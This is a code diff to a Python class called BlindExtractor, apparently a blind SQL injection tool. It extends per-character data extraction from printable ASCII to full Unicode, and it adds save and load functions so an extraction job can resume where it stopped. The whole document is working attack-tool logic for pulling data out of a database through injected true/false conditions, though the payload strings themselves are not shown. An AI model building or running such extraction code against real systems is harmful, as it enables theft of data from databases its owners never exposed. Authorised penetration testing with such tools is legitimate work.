@@ -58,6 +58,12 @@ class BlindExtractor:
 
     async def extract_char(self, param: str, where: str, query: str, pos: int) -> str:
         lo, hi = 32, 126
+        try:
+            ascii_expr = self.payloads["ascii"].format(query, pos)
+            if await self._is_true(param, where, f"{ascii_expr}>{hi}"):
+                lo, hi = 0, 0x10FFFF
+        except Exception:
+            pass
         ascii_expr = self.payloads["ascii"].format(query, pos)
         while lo < hi:
             mid = (lo + hi) // 2
@@ -75,3 +81,18 @@ class BlindExtractor:
             if progress:
                 progress(result)
         return result
+
+    def save_state(self, path: str, param: str, where: str, query: str,
+                   extracted: str, next_pos: int) -> None:
+        import json
+        with open(path, "w", encoding="utf-8") as f:
+            json.dump({"param": param, "where": where, "query": query,
+                       "extracted": extracted, "next_pos": next_pos},
+                      f, ensure_ascii=False, indent=2)
+
+    @staticmethod
+    def load_state(path: str) -> dict:
+        import json
+        with open(path, "r", encoding="utf-8") as f:
+            return json.load(f)
+
